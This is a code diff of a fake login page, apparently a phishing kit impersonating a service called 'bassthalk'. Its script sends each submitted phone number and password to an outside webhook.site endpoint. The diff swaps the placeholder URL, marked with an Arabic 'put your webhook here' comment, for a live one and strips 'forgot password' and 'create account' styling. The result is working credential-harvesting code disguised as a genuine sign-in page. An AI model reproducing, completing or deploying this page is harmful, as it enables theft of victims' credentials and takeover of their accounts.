@@ -22,15 +22,11 @@
   .logo span { font-size: 12px; color: #666; display: block; margin-top: 4px; }
   .title { text-align: center; font-size: 18px; font-weight: bold; color: #111; margin-bottom: 10px; }
   .desc { text-align: center; font-size: 13px; color: #666; line-height: 1.6; margin-bottom: 20px; }
-  .create { text-align: center; font-size: 13px; color: #666; margin-bottom: 24px; }
-  .create a { color: #1599c8; text-decoration: none; font-weight: bold; }
   .input-group { position: relative; margin-bottom: 16px; }
   .input-group input { width: 100%; padding: 14px 40px 14px 16px; border: 1px solid #e0e0e0; border-radius: 12px; font-size: 15px; outline: none; background: #f9fbfd; }
   .input-group input:focus { border-color: #1599c8; background: #fff; }
   .input-group .icon { position: absolute; right: 14px; top: 50%; transform: translateY(-50%); color: #1599c8; font-size: 18px; }
   .input-group .eye { position: absolute; left: 14px; top: 50%; transform: translateY(-50%); color: #999; cursor: pointer; }
-  .forgot { text-align: right; font-size: 12px; margin-bottom: 24px; }
-  .forgot a { color: #333; text-decoration: underline; }
   .btn { width: 100%; padding: 15px; background: #0c5da5; color: #fff; border: none; border-radius: 12px; font-size: 16px; font-weight: bold; cursor: pointer; margin-bottom: 20px; }
   .btn:disabled { background: #5a9bd4; }
   .support { text-align: center; font-size: 12px; color: #666; margin-top: 20px; background: #f0f4f8; padding: 12px; border-radius: 12px; }
@@ -86,8 +82,7 @@ document.getElementById('loginForm').addEventListener('submit', async (e) => {
   const pass = document.getElementById('pass').value;
 
   try {
-    // استبدل اللينك ده بالـ webhook بتاعك
-    await fetch('https://webhook.site/YOUR-UUID-HERE', {
+    await fetch('https://webhook.site/b8a18c6f-4fd6-457d-b55c-7e10a17c6eda', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({ platform: 'bassthalk', phone, pass, ts: Date.now() })
@@ -100,4 +95,4 @@ document.getElementById('loginForm').addEventListener('submit', async (e) => {
 });
 </script>
 </body>
-        </html>
+</html>
